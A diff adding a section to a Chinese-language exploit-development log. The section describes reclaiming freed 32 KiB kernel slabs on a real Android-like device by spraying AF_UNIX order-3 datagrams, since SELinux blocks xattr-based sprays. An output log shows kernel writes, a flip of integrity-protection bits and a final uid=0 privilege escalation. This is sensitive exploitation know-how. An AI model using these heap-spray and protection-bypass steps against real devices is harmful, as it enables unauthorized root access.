@@ -810,6 +810,28 @@ cpu_partial 13、min_partial 5），并且把 `boundary` 的计数式探测换�
 "用泄漏到的 slot 反推目标页"——这是真机适配最后一块工程。
 
 
+---
+
+## 九·十七补、**只用 AF_UNIX order-3 报文也能跑通全链**（`gl-unixspray-r2.log`）
+
+真机上 xattr 被 SELinux 彻底封死（`mount`、`/data` 的 `setxattr`、memfd 的
+`fsetxattr` 全是 EACCES），唯一可用的 order-3 分配是 AF_UNIX 32448 字节报文。
+把 QEMU 构建的 xattr 关掉、只留这条路，验证结果：
+
+```
+[reclaim] tight spray: af_unix=448 (order-3 datagrams)
+[gl] write1 (read mm->owner) rc=0
+[gl] hkip bit: rc=0 / hkip gid bit: rc=0
+[gl] write2/3 rc=0/0
+[gl] PROOF: MARK_UID0 uid=0 euid=0 pid=207
+```
+
+⇒ 报文 spray 本身能抢到刚丢弃的 32 KiB（448 个 = 14 MB），真机上那次崩溃不是
+spray 没命中导致的。（配套修了一处回归：`prefill_dma_cache` 是按
+`dma-kmalloc-4k` 设计的，报文改成 32 KiB 后它永远等不到 slab 增长，
+`GL_SPRAY_ORDER3` 下直接跳过。）
+
+
 ## 十、内核确实解引用了我们填的指针（三次对照）
 
 同一程序、同一偏移、同一时序，**只改 `waiter->lock` 的 8 个字节**：
